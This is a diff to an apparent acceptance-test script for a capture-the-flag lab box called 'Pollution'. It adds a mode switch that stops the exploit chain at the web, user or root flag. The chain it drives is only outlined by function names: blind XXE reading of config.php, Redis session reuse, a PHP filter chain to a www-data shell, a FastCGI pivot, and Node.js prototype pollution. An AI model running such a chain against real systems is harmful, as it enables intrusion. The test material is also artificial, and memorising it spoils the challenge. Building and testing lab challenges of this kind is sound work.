@@ -20,7 +20,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 import requests
 from php_filter_chain_generator import generate_filter_chain
 
-BASE = "http://collect.trytopwn.test"
+BASE = "http://pollution-target"
 FORUM = "http://forum.collect.trytopwn.test"
 DEVELOPERS = "http://developers.collect.trytopwn.test"
 CALLBACK_HOST = "pollution-attacker"
@@ -28,6 +28,9 @@ CALLBACK_PORT = 8001
 EXPECTED_WEB = os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+POLLUTION_MODE = os.environ.get("POLLUTION_MODE", "root")
+if POLLUTION_MODE not in {"web", "user", "root"}:
+    raise SystemExit("POLLUTION_MODE must be web, user or root")
 
 
 def check(condition: bool, message: str) -> None:
@@ -405,7 +408,9 @@ def main() -> None:
         account = register_main_user()
         role_token = get_role_token()
         promote_collect_account(account, role_token)
-        api_user, api_password = register_internal_api_user(account)
+        api_user = api_password = None
+        if POLLUTION_MODE == "root":
+            api_user, api_password = register_internal_api_user(account)
 
         print("[2/6] Blind XXE, source disclosure and credential recovery", flush=True)
         disclosed_config = read_file_via_xxe(account, server, "/var/www/collect/public/config.php")
@@ -421,16 +426,23 @@ def main() -> None:
 
         print("[3/6] Redis-backed session manipulation", flush=True)
         session_id = reuse_redis_session(account, redis_password, developer_auth)
+        if POLLUTION_MODE == "web":
+            print("ACCEPTANCE PASS: Pollution Web Challenge stopped after the exact Web Flag", flush=True)
+            return
 
         print("[4/6] PHP filter chain and FastCGI pivot", flush=True)
         get_www_data_shell(session_id, developer_auth)
         verify_victor_fastcgi(session_id, developer_auth)
+        if POLLUTION_MODE == "user":
+            print("ACCEPTANCE PASS: Pollution User Challenge stopped after the exact User Flag", flush=True)
+            return
 
         print("[5/6] Node.js prototype pollution", flush=True)
         exploit_node_prototype_pollution(session_id, api_user, api_password, db_password, developer_auth)
 
         print("[6/6] Full-chain acceptance", flush=True)
         print("Pollution complete player-path E2E: PASS", flush=True)
+        print("ACCEPTANCE PASS: Pollution Root Challenge completed from a clean target", flush=True)
     finally:
         server.shutdown()
 
